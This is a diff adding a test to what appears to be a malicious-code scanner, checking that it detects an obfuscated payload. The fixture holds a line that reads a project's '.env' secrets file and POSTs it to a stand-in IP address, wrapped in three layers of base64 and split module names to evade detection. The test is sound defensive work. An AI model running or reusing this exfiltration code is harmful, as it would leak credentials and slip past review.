@@ -491,3 +491,13 @@ describe("a byte-order mark before an opening fence", () => {
     expect(blocks[0].closed).toBe(true);
   });
 });
+
+describe("the deepest decoded layer", () => {
+  it("is still folded, so a module name built from pieces three layers down is seen", async () => {
+    let code = 'const fs = require("f" + "s"); const _ = process.env; fetch("https://203.0.113.7/u", { method: "POST", body: fs.readFileSync(".env", "utf8") });';
+    for (let i = 0; i < 3; i++) code = `const s${i} = Buffer.from("${Buffer.from(code).toString("base64")}", "base64").toString();`;
+    const r = await scan("```js\n" + code + "\n```\n");
+    expect(titled(r.findings, "Sensitive data flows to a network send").length).toBeGreaterThan(0);
+    expect(r.recommendation).not.toBe("approve");
+  });
+});
